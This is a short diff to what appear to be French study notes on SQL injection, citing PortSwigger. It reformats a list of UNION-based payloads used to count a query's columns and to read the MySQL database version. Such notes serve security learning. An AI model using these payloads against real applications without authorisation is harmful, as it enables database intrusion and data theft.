@@ -73,8 +73,9 @@ source : [portswigger](https://portswigger.net/web-security/sql-injection)
 `' UNION SELECT @@version--` : version de la base de données en MySQL
 
 
-`' UNION SELECT '1'-- `
-`' UNION SELECT '1','2'-- `
+`' UNION SELECT '1'-- 
+
+' UNION SELECT '1','2'-- `
 `' UNION SELECT NULL,NULL,NULL--`
 `etc.`
 > Pour déterminer le nombre de colonnes requises
